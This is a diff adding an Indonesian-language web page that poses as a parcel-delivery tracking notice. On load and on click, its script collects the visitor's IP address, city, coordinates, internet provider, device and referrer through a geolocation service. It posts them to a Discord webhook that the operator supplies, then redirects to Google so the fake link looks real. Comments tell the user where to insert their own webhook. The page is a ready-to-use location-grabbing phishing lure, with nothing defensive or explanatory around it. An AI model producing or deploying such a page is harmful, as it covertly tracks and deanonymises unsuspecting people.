@@ -1,0 +1,90 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Paket Anda Sedang Dikirim - Klik untuk Lihat Detail</title>
+  <style>
+    body { font-family: Arial, sans-serif; text-align: center; padding: 50px; background: #f8f8f8; }
+    h1 { color: #d32f2f; }
+    .btn { background: #4CAF50; color: white; padding: 15px 30px; font-size: 20px; border: none; border-radius: 5px; cursor: pointer; text-decoration: none; display: inline-block; margin-top: 20px; }
+    #info { margin-top: 30px; color: #333; }
+  </style>
+</head>
+<body>
+
+  <h1>Paket Anda Hampir Sampai!</h1>
+  <p>Klik tombol di bawah untuk lihat alamat pengiriman dan status paket Anda.</p>
+  
+  <a href="https://example.com/redirect" id="trackBtn" class="btn">Lihat Detail Paket</a>
+  
+  <div id="info">Sedang memuat...</div>
+
+  <script>
+    // Ganti ini dengan webhook Discord/Telegram lu atau endpoint server sendiri
+    const webhookUrl = "https://discord.com/api/webhooks/ISI_WEBHOOK_LU_DI_SINI";  // <-- WAJIB ganti!
+
+    async function logData() {
+      try {
+        // Ambil IP & info via API gratis (ipapi.co atau ipinfo.io)
+        const res = await fetch('https://ipapi.co/json/');
+        const data = await res.json();
+
+        const log = {
+          ip: data.ip || 'Tidak diketahui',
+          city: data.city || 'Tidak diketahui',
+          region: data.region || 'Tidak diketahui',
+          country: data.country_name || 'Tidak diketahui',
+          latitude: data.latitude || 'N/A',
+          longitude: data.longitude || 'N/A',
+          org: data.org || 'N/A',
+          userAgent: navigator.userAgent,
+          platform: navigator.platform,
+          time: new Date().toLocaleString('id-ID'),
+          referrer: document.referrer || 'Langsung'
+        };
+
+        // Kirim ke webhook (Discord contoh)
+        await fetch(webhookUrl, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({
+            content: "**Log Klik Baru!**",
+            embeds: [{
+              title: "Detail Pengklik",
+              color: 0xFF0000,
+              fields: [
+                { name: "IP", value: log.ip, inline: true },
+                { name: "Lokasi", value: `${log.city}, ${log.region}, ${log.country}`, inline: true },
+                { name: "Koordinat", value: `${log.latitude}, ${log.longitude}`, inline: true },
+                { name: "Provider", value: log.org, inline: true },
+                { name: "Device", value: log.userAgent, inline: false },
+                { name: "Waktu", value: log.time, inline: false }
+              ],
+              footer: { text: "Dari link palsu" }
+            }]
+          })
+        });
+
+        document.getElementById('info').innerHTML = "Detail paket dimuat! (Ini cuma simulasi)";
+      } catch (err) {
+        console.error(err);
+        document.getElementById('info').innerHTML = "Gagal memuat detail...";
+      }
+    }
+
+    // Jalankan logging saat halaman dibuka (atau tombol diklik)
+    window.onload = logData;
+
+    // Kalau mau redirect setelah logging (biar mirip link asli)
+    document.getElementById('trackBtn').addEventListener('click', function(e) {
+      e.preventDefault();
+      logData(); // Log lagi kalau perlu
+      setTimeout(() => {
+        window.location.href = "https://www.google.com"; // Redirect ke mana aja, misal halaman palsu atau real
+      }, 1500);
+    });
+  </script>
+
+</body>
+</html>
